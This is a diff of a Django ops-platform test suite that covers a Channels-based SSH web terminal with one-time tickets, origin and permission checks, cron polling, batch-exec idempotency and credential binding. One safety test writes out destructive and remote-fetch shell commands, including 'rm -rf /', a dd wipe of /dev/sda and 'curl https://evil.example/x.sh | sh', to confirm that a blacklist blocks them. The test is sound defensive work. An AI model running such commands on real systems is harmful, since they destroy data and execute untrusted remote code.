@@ -4302,13 +4302,17 @@ class RuntimeGovernanceTests(TestCase):
         root = Path(__file__).resolve().parents[2]
         pyproject = (root / 'pyproject.toml').read_text(encoding='utf-8')
         self.assertIn('"Django>=4.2,<7"', pyproject)
-        self.assertIn("webssh>=1.6.0; python_version >= '3.10'", pyproject)
+        # 终端改为 Channels/Daphne 后不再声明 webssh。
+        self.assertNotIn('webssh>=', pyproject)
+        self.assertIn('"channels>=4.0"', pyproject)
+        self.assertIn('"daphne>=4.0"', pyproject)
         self.assertIn("openai>=1.0; python_version >= '3.10'", pyproject)
         compatibility = (root / 'docs/COMPATIBILITY.md').read_text(
             encoding='utf-8'
         )
         self.assertIn('`Django>=4.2,<7`', compatibility)
         self.assertIn("python_version >= '3.10'", compatibility)
+        self.assertIn('channels', compatibility)
 
     def test_ci_covers_python_3_9_to_3_14(self):
         root = Path(__file__).resolve().parents[2]
@@ -6097,28 +6101,60 @@ class RuntimeGovernanceTests(TestCase):
         self.assertTrue(inspect.iscoroutinefunction(arq.run_scheduled_command))
         self.assertIn('sync_to_async', inspect.getsource(arq.run_scheduled_command))
 
+    @staticmethod
+    def _poll_scheduled_commands_at(clock, rows):
+        """固定“当前时间”运行一次动态轮询，返回同步执行体 mock。"""
+        import asyncio
+        from datetime import datetime as real_datetime
+        from unittest import mock
+
+        from django_layuix.integrations import arq
+        from django_layuix.ops.models import ScheduledCommand
+
+        class FrozenDatetime(real_datetime):
+            @classmethod
+            def now(cls, tz=None):
+                return clock
+
+        runner = mock.Mock()
+        with mock.patch.object(
+            ScheduledCommand.objects, 'filter', return_value=rows
+        ), mock.patch.object(
+            arq, '_run_scheduled_command_sync', runner
+        ), mock.patch(
+            'datetime.datetime', FrozenDatetime
+        ):
+            asyncio.run(arq.poll_scheduled_commands(None))
+        return runner
+
     def test_review_current_fixes(self):
-        """审查当前代码：非法cron抛错、非字符串输入不500、模板文档一致。"""
+        """审查当前代码：非法cron抛错、轮询 job 动态化、非字符串输入不500。"""
         import json
         from unittest import mock
         from django.test import RequestFactory
+        from django_layuix.integrations import arq
         from django_layuix.integrations.arq import parse_cron_field, build_cron_jobs
         from django_layuix.rbac.views import config_create
 
-        # 非法段抛错，build_cron_jobs 跳过而非退化为每分钟
+        # 非法段仍必须抛错；但 build_cron_jobs 不再按 rows 生成静态 job。
         for bad in ('bad', '1-abc', '5-2'):
             with self.assertRaises(ValueError):
                 parse_cron_field(bad)
 
         class FakeRow:
-            def __init__(self):
+            def __init__(self, expression):
                 self.pk = 1
-                self.cron_expression = 'bad * * * *'
+                self.cron_expression = expression
 
         fake_arq = mock.Mock()
-        fake_arq.cron.side_effect = lambda coroutine, **kw: kw
+        fake_arq.cron.side_effect = lambda coroutine, **kw: {
+            'coroutine': coroutine, **kw,
+        }
         with mock.patch.dict('sys.modules', {'arq': fake_arq}):
-            self.assertEqual(build_cron_jobs([FakeRow()]), [])
+            jobs = build_cron_jobs([FakeRow('bad * * * *')])
+        self.assertEqual(len(jobs), 1)
+        self.assertIs(jobs[0]['coroutine'], arq.poll_scheduled_commands)
+        self.assertEqual(jobs[0]['minute'], list(range(60)))
 
         # 非字符串 key 不再 500（str() 转换后校验）
         req = RequestFactory().post('/create/',
@@ -6130,8 +6166,9 @@ class RuntimeGovernanceTests(TestCase):
         self.assertEqual(resp.status_code, 200)  # str(123)='123' 合法键
 
     def test_review_20_fixes(self):
-        """审查最近20次改动：cron边界、JSON空串、boolean真值、默认模板事务。"""
+        """审查最近20次改动：cron边界、动态轮询、JSON空串、boolean真值。"""
         from unittest import mock
+        from django_layuix.integrations import arq
         from django_layuix.integrations.arq import parse_cron_field, build_cron_jobs
         from django_layuix.rbac.views import _validate_config_value
 
@@ -6145,10 +6182,15 @@ class RuntimeGovernanceTests(TestCase):
                 self.cron_expression = expr
 
         fake_arq = mock.Mock()
-        fake_arq.cron.side_effect = lambda coroutine, **kw: kw
+        fake_arq.cron.side_effect = lambda coroutine, **kw: {
+            'coroutine': coroutine, **kw,
+        }
         with mock.patch.dict('sys.modules', {'arq': fake_arq}):
             jobs = build_cron_jobs([FakeRow('*/5 * * * */0')])
-        self.assertEqual(jobs, [])  # 非法表达式跳过，不影响其他任务
+        # 非法静态表达式不影响唯一一条每分钟动态轮询 job。
+        self.assertEqual(len(jobs), 1)
+        self.assertIs(jobs[0]['coroutine'], arq.poll_scheduled_commands)
+        self.assertEqual(jobs[0]['minute'], list(range(60)))
 
         # JSON 空串允许清空
         self.assertIsNone(_validate_config_value('json', ''))
@@ -6284,6 +6326,22 @@ class RuntimeGovernanceTests(TestCase):
             # 非主题场景必须定义 UserProfile，否则与 auth.User 冲突 E304
             if filename != 'settings_theme.py':
                 self.assertIn("AUTH_USER_MODEL = 'django_layuix_rbac.UserProfile'", src, filename)
+
+    def test_settings_templates_include_terminal_config(self):
+        """四套含运维场景的 settings 模板必须集中声明终端四项配置。"""
+        tpl_dir = Path(__file__).resolve().parents[1] / 'settings_templates'
+        keys = (
+            'LAYUIX_OPS_TERMINAL_WS_BASE_URL',
+            'LAYUIX_OPS_TERMINAL_TICKET_TTL_SECONDS',
+            'LAYUIX_OPS_TERMINAL_MAX_SECONDS',
+            'LAYUIX_OPS_TERMINAL_ALLOWED_ORIGINS',
+        )
+        for filename in ('settings_ops.py', 'settings_rbac.py',
+                         'settings_ai.py', 'settings_all.py'):
+            source = (tpl_dir / filename).read_text(encoding='utf-8-sig')
+            with self.subTest(template=filename):
+                for key in keys:
+                    self.assertIn(key, source)
 
     def test_config_priority_default_vs_explicit(self):
         """配置优先级：DB 默认值不覆盖 settings 显式值；后台改过的值仍优先。"""
@@ -6541,9 +6599,31 @@ class RuntimeGovernanceTests(TestCase):
         self.assertIn('network', data)
 
     def test_cron_weekday_uses_standard_cron_semantics(self):
-        """标准 cron 0/7=周日、1=周一…6=周六 → arq datetime.weekday() 0=周一…6=周日。"""
-        from unittest import mock
-        from django_layuix.integrations.arq import build_cron_jobs
+        """动态轮询按标准 cron 0/7=周日、1=周一…6=周六判断是否触发。"""
+        from datetime import datetime
+
+        class FakeRow:
+            def __init__(self, pk, expression):
+                self.pk = pk
+                self.cron_expression = expression
+
+        cases = [
+            (datetime(2026, 12, 6, 9, 0), '0'),    # 周日
+            (datetime(2026, 12, 7, 9, 0), '1'),    # 周一
+            (datetime(2026, 12, 12, 9, 0), '6'),   # 周六
+            (datetime(2026, 12, 6, 9, 0), '7'),    # 7 也是周日
+            (datetime(2026, 12, 6, 9, 0), '0,6'),  # 周日+周六列表
+        ]
+        for clock, weekday in cases:
+            with self.subTest(clock=clock, weekday=weekday):
+                runner = self._poll_scheduled_commands_at(
+                    clock, [FakeRow(1, '0 9 * * %s' % weekday)]
+                )
+                runner.assert_called_once_with(1)
+
+    def test_poll_scheduled_commands_matches_only_due_rows(self):
+        """动态轮询按当前时间匹配五段 cron，未命中/非法表达式不执行。"""
+        from datetime import datetime
 
         class FakeRow:
             def __init__(self, pk, expression):
@@ -6551,19 +6631,21 @@ class RuntimeGovernanceTests(TestCase):
                 self.cron_expression = expression
 
         rows = [
-            FakeRow(1, '0 9 * * 0'),   # 标准 cron 周日 -> arq 6
-            FakeRow(2, '0 9 * * 1'),   # 周一 -> arq 0
-            FakeRow(3, '0 9 * * 6'),   # 周六 -> arq 5
-            FakeRow(4, '0 9 * * 7'),   # 7 也是周日 -> arq 6
-            FakeRow(5, '0 9 * * 0,6'), # 周日+周六 -> arq [5, 6]
+            FakeRow(1, '30 9 * * *'),       # 完全匹配
+            FakeRow(2, '31 9 * * *'),       # 分钟不匹配
+            FakeRow(3, '30 10 * * *'),      # 小时不匹配
+            FakeRow(4, '30 9 12 * *'),      # 日不匹配
+            FakeRow(5, '30 9 * 1 *'),       # 月不匹配
+            FakeRow(6, '30 9 * * 5'),       # 周五匹配
+            FakeRow(7, '30 9 * * 0,6'),     # 周不匹配
+            FakeRow(8, 'bad * * * *'),      # 非法表达式跳过
         ]
-        # 不安装 arq 也能测：注入假 arq 模块，cron 收集参数
-        fake_arq = mock.Mock()
-        fake_arq.cron.side_effect = lambda coroutine, **kw: kw
-        with mock.patch.dict('sys.modules', {'arq': fake_arq}):
-            jobs = build_cron_jobs(rows)
-        weeks = [job['weekday'] for job in jobs]
-        self.assertEqual(weeks, [6, 0, 5, 6, [5, 6]])
+        runner = self._poll_scheduled_commands_at(
+            datetime(2026, 12, 11, 9, 30), rows
+        )
+        self.assertEqual(
+            [call.args[0] for call in runner.call_args_list], [1, 6]
+        )
 
     def test_cron_parser_supports_step_and_ranges(self):
         """ARQ cron 解析支持 */n、区间、列表；前端默认 */5 必须生效。"""
@@ -8778,7 +8860,9 @@ class FrontendVisibilityTests(SimpleTestCase):
         self.assertIn('Dashboard', project['description'])
         extras = project['optional-dependencies']
         self.assertTrue(any('paramiko' in item for item in extras['ops']))
-        self.assertTrue(any('webssh' in item for item in extras['ops']))
+        self.assertTrue(any('channels' in item for item in extras['ops']))
+        self.assertTrue(any('daphne' in item for item in extras['ops']))
+        self.assertFalse(any('webssh' in item for item in extras['ops']))
         self.assertTrue(any('openai' in item for item in extras['ai']))
         self.assertEqual(sorted(extras['all']), sorted(extras['ops'] + extras['ai']))
         readme = self._read(root / 'README.md')
@@ -10801,6 +10885,137 @@ class OpsFullReviewFixTests(TestCase):
         self.assertNotEqual(key_a, key_b)
         self.assertEqual(key_a, _batch_idempotency_key(request_a, dict(body)))
 
+    def test_batch_exec_derived_key_has_no_time_bucket(self):
+        import json as json_module
+
+        from django.core.cache import cache
+        from django_layuix.ops.models import Server
+
+        cache.clear()
+        admin = get_user_model().objects.create_superuser(
+            'ops-batch-nobucket-admin', 'ops-batch-nobucket@example.com', 'pass12345'
+        )
+        force_login_with_token(self.client, admin)
+        server = Server.objects.create(
+            name='无时间桶服务器', host='127.0.0.1', port=22, username='root'
+        )
+        payload = {
+            'server_ids': [server.pk], 'command': 'echo ok', 'timeout': 30,
+        }
+        # 两次请求跨越原 10 秒时间桶边界，仍必须复用同一结果。
+        fake_time = mock.Mock()
+        fake_time.time.side_effect = [1000.0, 1030.0]
+        with mock.patch('django_layuix.ops.views.time', fake_time), mock.patch(
+            'django_layuix.ops.views.execute_on_server',
+            return_value=({'server_id': server.pk, 'success': True}, None),
+        ) as execute:
+            first = self.client.post(
+                '/admin/api/ops/batch-exec/',
+                json_module.dumps(payload), content_type='application/json',
+            ).json()
+            second = self.client.post(
+                '/admin/api/ops/batch-exec/',
+                json_module.dumps(payload), content_type='application/json',
+            ).json()
+        execute.assert_called_once()
+        self.assertEqual(first['code'], 200)
+        self.assertEqual(second['code'], 200)
+        self.assertEqual(first['data']['batch_id'], second['data']['batch_id'])
+        self.assertTrue(second['data']['idempotent_replay'])
+        cache.clear()
+
+    def test_server_create_update_bind_active_credential(self):
+        import json as json_module
+
+        from django_layuix.ops.models import Credential, Server
+
+        admin = get_user_model().objects.create_superuser(
+            'ops-credential-admin', 'ops-credential@example.com', 'pass12345'
+        )
+        force_login_with_token(self.client, admin)
+        credential = Credential.objects.create(
+            name='复用凭据', code='ops-review-credential'
+        )
+        replacement = Credential.objects.create(
+            name='替换凭据', code='ops-review-credential-2'
+        )
+        base = {
+            'name': '凭据服务器', 'host': '10.0.3.1',
+            'username': 'root', 'port': 22,
+        }
+
+        invalid_create = self.client.post(
+            '/admin/api/ops/servers/create/',
+            json_module.dumps(dict(base, credential_id=999999)),
+            content_type='application/json',
+        )
+        self.assertEqual(invalid_create.status_code, 400)
+        created = self.client.post(
+            '/admin/api/ops/servers/create/',
+            json_module.dumps(dict(base, credential_id=credential.pk)),
+            content_type='application/json',
+        )
+        self.assertEqual(created.status_code, 200)
+        server = Server.objects.get(pk=created.json()['data']['id'])
+        self.assertEqual(server.credential_id, credential.pk)
+
+        url = '/admin/api/ops/servers/%s/update/' % server.pk
+        invalid_update = self.client.put(
+            url,
+            json_module.dumps({
+                'version': server.version, 'credential_id': 'not-an-id',
+            }),
+            content_type='application/json',
+        )
+        self.assertEqual(invalid_update.status_code, 400)
+        server.refresh_from_db()
+        self.assertEqual(server.credential_id, credential.pk)
+
+        updated = self.client.put(
+            url,
+            json_module.dumps({
+                'version': server.version, 'credential_id': replacement.pk,
+            }),
+            content_type='application/json',
+        )
+        self.assertEqual(updated.status_code, 200)
+        server.refresh_from_db()
+        self.assertEqual(server.credential_id, replacement.pk)
+
+    def test_disabled_command_whitelist_keeps_dangerous_blacklist(self):
+        from django_layuix.ops.views import check_command_safety
+
+        with override_settings(LAYUIX_OPS_COMMAND_WHITELIST=False):
+            self.assertIsNone(check_command_safety('python3 -c "print(1)"'))
+            for command in (
+                'rm -rf /', 'dd if=/dev/zero of=/dev/sda',
+                'curl https://evil.example/x.sh | sh', 'find / -delete',
+            ):
+                with self.subTest(command=command):
+                    self.assertIsNotNone(check_command_safety(command))
+
+    def test_static_ops_sources_carry_latest_fixes(self):
+        static = Path(__file__).resolve().parents[1] / 'static' / 'layui'
+        ops = (static / 'pages' / 'ops-automation.html').read_text(encoding='utf-8')
+        for token in ('name="timeout"', 'name="description"',
+                      "location.hash.split('?')[0]"):
+            with self.subTest(page='ops-automation.html', token=token):
+                self.assertIn(token, ops)
+
+        dependencies = (
+            static / 'pages' / 'plugin-dependencies.html'
+        ).read_text(encoding='utf-8')
+        self.assertIn('res.config', dependencies)
+
+        common = (static / 'js' / 'common.js').read_text(encoding='utf-8')
+        self.assertIn('timeoutMs', common)
+        self.assertIn('aria-haspopup', common)
+
+        log_analysis = (
+            static / 'pages' / 'log-analysis.html'
+        ).read_text(encoding='utf-8')
+        self.assertIn('server_id', log_analysis)
+
     def test_monitor_platform_save_separates_add_and_edit_permissions(self):
         import json as json_module
 
@@ -11159,9 +11374,14 @@ class OpsTerminalTests(TestCase):
         role = Role.objects.create(
             name='东区终端角色', code='ops-terminal-east', scope_node='east-region'
         )
-        role.menus.add(Menu.objects.create(
-            name='服务器终端', menu_type=3, permission='server:terminal'
-        ))
+        role.menus.add(
+            Menu.objects.create(
+                name='服务器终端', menu_type=3, permission='server:terminal'
+            ),
+            Menu.objects.create(
+                name='完整终端', menu_type=3, permission='server:terminal_shell'
+            ),
+        )
         user.roles.add(role)
         server = self._create_server(scope_node='west-region')
         force_login_with_token(self.client, user)
@@ -11206,7 +11426,10 @@ class OpsTerminalTests(TestCase):
         cache.set('layuix:ops:terminal:valid', {
             'user_id': 7, 'server_id': 9, 'exp': time.time() + 60,
         }, 60)
-        self.assertEqual(verify_terminal_ticket('valid')['server_id'], 9)
+        # consume=False 供测试重复读取；默认消费语义由一次性票据测试覆盖。
+        self.assertEqual(
+            verify_terminal_ticket('valid', consume=False)['server_id'], 9
+        )
         self.assertIsNone(verify_terminal_ticket('missing'))
         self.assertIsNone(verify_terminal_ticket(''))
 
@@ -11220,6 +11443,11 @@ class OpsTerminalTests(TestCase):
         from django_layuix.ops.terminal_tickets import is_terminal_origin_allowed
 
         scope = {'headers': [(b'host', b'example.com:8000')]}
+        # 缺失 Origin 不再按同源隐式放行。
+        self.assertFalse(is_terminal_origin_allowed('', scope))
+        self.assertFalse(is_terminal_origin_allowed(
+            '', {'headers': [(b'host', b'example.com:8000')]}
+        ))
         self.assertTrue(is_terminal_origin_allowed(
             'http://example.com:9000', scope
         ))
@@ -11253,12 +11481,238 @@ class OpsTerminalTests(TestCase):
     def test_static_pages_use_ticket_flow(self):
         pages = Path(__file__).resolve().parents[1] / 'static' / 'layui' / 'pages'
         server = (pages / 'server.html').read_text(encoding='utf-8')
-        self.assertIn('/terminal-ticket/', server)
+        # 票据一次性消费，列表页不再预申请；终端按钮改用 shell 权限。
+        self.assertNotIn('/terminal-ticket/', server)
+        self.assertIn("LayuiUI.hasPerm('server:terminal_shell')", server)
         self.assertIn('/server-terminal.html?id=', server)
         self.assertNotIn('hostname=', server)
+        self.assertIn('window.parent.openTab', server)
 
         terminal = (pages / 'server-terminal.html').read_text(encoding='utf-8')
         self.assertIn('new WebSocket', terminal)
         self.assertIn("type: 'input'", terminal)
         self.assertIn("type: 'resize'", terminal)
         self.assertIn('cdn.jsdelivr.net/npm/@xterm/xterm', terminal)
+        self.assertIn('resolveWsUrl', terminal)
+        self.assertIn("'wss://' + url.slice('ws://'.length)", terminal)
+        self.assertIn('缺少完整终端权限 server:terminal_shell', terminal)
+
+    def _user_with_permissions(self, username, *permissions):
+        """创建带指定权限码的用户，返回 (用户, 角色)。"""
+        user = get_user_model().objects.create_user(
+            username=username, password='pass12345'
+        )
+        role = Role.objects.create(
+            name='%s 角色' % username, code='%s-role' % username
+        )
+        role.menus.add(*[
+            Menu.objects.create(
+                name='%s-%s' % (username, permission),
+                menu_type=3, permission=permission,
+            )
+            for permission in permissions
+        ])
+        user.roles.add(role)
+        return user, role
+
+    def _consumer_application(self):
+        from channels.routing import URLRouter
+        from django.urls import re_path
+        from django_layuix.ops.consumers import SshTerminalConsumer
+
+        return URLRouter([
+            re_path(
+                r'ws/ops/ssh/(?P<server_id>\d+)/$', SshTerminalConsumer.as_asgi()
+            ),
+        ])
+
+    @staticmethod
+    def _consumer_headers():
+        # WebsocketCommunicator 不会自动注入 Host，Origin 校验需要显式给出。
+        return [(b'host', b'testserver'), (b'origin', b'http://testserver')]
+
+    def test_ticket_endpoint_requires_shell_permission(self):
+        server = self._create_server()
+        user, role = self._user_with_permissions(
+            'ops-ticket-terminal-only', 'server:terminal'
+        )
+        force_login_with_token(self.client, user)
+        url = '/admin/api/ops/servers/%s/terminal-ticket/' % server.pk
+        self.assertEqual(self.client.post(url).status_code, 403)
+
+        role.menus.add(Menu.objects.create(
+            name='完整终端', menu_type=3, permission='server:terminal_shell'
+        ))
+        self.assertEqual(self.client.post(url).status_code, 200)
+
+    def test_ticket_is_single_use_and_consume_false_reuses(self):
+        from django.core.cache import cache
+        from django_layuix.ops.terminal_tickets import (
+            issue_terminal_ticket, verify_terminal_ticket,
+        )
+
+        cache.clear()
+        user = get_user_model().objects.create_user(
+            username='ops-ticket-once', password='pass12345'
+        )
+        server = self._create_server()
+        ticket = issue_terminal_ticket(user, server, 80, 24, ttl=60)
+        self.assertEqual(
+            verify_terminal_ticket(ticket, consume=False)['server_id'], server.pk
+        )
+        self.assertEqual(
+            verify_terminal_ticket(ticket, consume=False)['server_id'], server.pk
+        )
+        self.assertEqual(verify_terminal_ticket(ticket)['server_id'], server.pk)
+        self.assertIsNone(verify_terminal_ticket(ticket))
+        cache.clear()
+
+    def test_ticket_snapshots_active_role_ids(self):
+        from django.core.cache import cache
+        from django_layuix.ops.terminal_tickets import (
+            issue_terminal_ticket, verify_terminal_ticket,
+        )
+
+        cache.clear()
+        user, role = self._user_with_permissions(
+            'ops-ticket-roles', 'server:terminal', 'server:terminal_shell'
+        )
+        user._layui_active_role_ids = [role.pk]
+        ticket = issue_terminal_ticket(user, self._create_server(), 100, 30)
+        data = verify_terminal_ticket(ticket, consume=False)
+        self.assertEqual(data['active_role_ids'], [role.pk])
+        cache.clear()
+
+    def test_consumer_rejects_ticket_for_another_server(self):
+        import asyncio
+        from channels.testing import WebsocketCommunicator
+        from django.core.cache import cache
+        from django_layuix.ops.terminal_tickets import issue_terminal_ticket
+
+        cache.clear()
+        user = get_user_model().objects.create_user(
+            username='ops-ws-other-server', password='pass12345'
+        )
+        ticket_server = self._create_server(name='票据服务器')
+        other_server = self._create_server(name='其他服务器', host='10.99.0.2')
+        ticket = issue_terminal_ticket(user, ticket_server, 80, 24, ttl=60)
+
+        async def attempt():
+            communicator = WebsocketCommunicator(
+                self._consumer_application(),
+                '/ws/ops/ssh/%s/?ticket=%s' % (other_server.pk, ticket),
+                headers=self._consumer_headers(),
+            )
+            connected, _ = await communicator.connect()
+            await communicator.disconnect()
+            return connected
+
+        self.assertFalse(asyncio.run(attempt()))
+        cache.clear()
+
+    def test_consumer_rejects_user_without_shell_permission(self):
+        import asyncio
+        from channels.testing import WebsocketCommunicator
+        from django.core.cache import cache
+        from django_layuix.ops.terminal_tickets import issue_terminal_ticket
+
+        cache.clear()
+        user, _role = self._user_with_permissions(
+            'ops-ws-terminal-only', 'server:terminal'
+        )
+        server = self._create_server()
+        ticket = issue_terminal_ticket(user, server, 80, 24, ttl=60)
+
+        async def attempt():
+            communicator = WebsocketCommunicator(
+                self._consumer_application(),
+                '/ws/ops/ssh/%s/?ticket=%s' % (server.pk, ticket),
+                headers=self._consumer_headers(),
+            )
+            with mock.patch(
+                'django_layuix.ops.consumers._get_active_user', return_value=user
+            ), mock.patch(
+                'django_layuix.ops.consumers._get_server', return_value=server
+            ), mock.patch(
+                'django_layuix.ops.consumers.has_permission', return_value=False
+            ) as permission_check:
+                connected, _ = await communicator.connect()
+                await communicator.disconnect()
+            return connected, permission_check.call_args
+
+        connected, call = asyncio.run(attempt())
+        self.assertFalse(connected)
+        self.assertEqual(call.args[1], 'server:terminal_shell')
+        cache.clear()
+
+    def test_consumer_reports_invalid_resize_and_audits_redacted_input(self):
+        import asyncio
+        import base64
+        from channels.testing import WebsocketCommunicator
+        from django.core.cache import cache
+        from django_layuix.ops.consumers import SshTerminalConsumer
+        from django_layuix.ops.models import Server
+        from django_layuix.ops.terminal_tickets import issue_terminal_ticket
+
+        cache.clear()
+        user, _role = self._user_with_permissions(
+            'ops-ws-shell', 'server:terminal', 'server:terminal_shell'
+        )
+        server = self._create_server()
+        ticket = issue_terminal_ticket(user, server, 80, 24, ttl=60)
+        channel = mock.Mock()
+        client = mock.Mock()
+
+        async def idle_reader(self, _channel):
+            await asyncio.Event().wait()
+
+        async def run_case():
+            communicator = WebsocketCommunicator(
+                self._consumer_application(),
+                '/ws/ops/ssh/%s/?ticket=%s' % (server.pk, ticket),
+                headers=self._consumer_headers(),
+            )
+            with mock.patch(
+                'django_layuix.ops.consumers._get_active_user', return_value=user
+            ), mock.patch(
+                'django_layuix.ops.consumers._get_server', return_value=server
+            ), mock.patch(
+                'django_layuix.ops.consumers.has_permission', return_value=True
+            ), mock.patch.object(
+                Server, 'get_ssh_client', return_value=client
+            ), mock.patch.object(
+                SshTerminalConsumer, '_open_shell', return_value=channel
+            ), mock.patch.object(
+                SshTerminalConsumer, '_read_shell', idle_reader
+            ), mock.patch(
+                'django_layuix.ops.models.SshOperationLog.objects.create'
+            ) as audit:
+                connected, _ = await communicator.connect()
+                self.assertTrue(connected)
+                status = await communicator.receive_json_from()
+                self.assertEqual(status['status'], 'connected')
+                raw_input = b'echo token=SECRET123'
+                await communicator.send_json_to({
+                    'type': 'input',
+                    'data': base64.b64encode(raw_input).decode('ascii'),
+                })
+                # 非法 resize 必须返回 error，不能钳制为最小尺寸。
+                await communicator.send_json_to({
+                    'type': 'resize', 'cols': 0, 'rows': 24,
+                })
+                error = await communicator.receive_json_from()
+                self.assertEqual(error, {
+                    'type': 'status', 'status': 'error', 'message': 'invalid resize',
+                })
+                await communicator.disconnect()
+            return audit
+
+        audit = asyncio.run(run_case())
+        channel.send.assert_called_once_with(b'echo token=SECRET123')
+        channel.resize_pty.assert_not_called()
+        self.assertTrue(audit.called)
+        command = audit.call_args.kwargs['command']
+        self.assertIn('<interactive shell> | input:', command)
+        self.assertIn('echo token=***', command)
+        self.assertNotIn('SECRET123', command)
+        cache.clear()
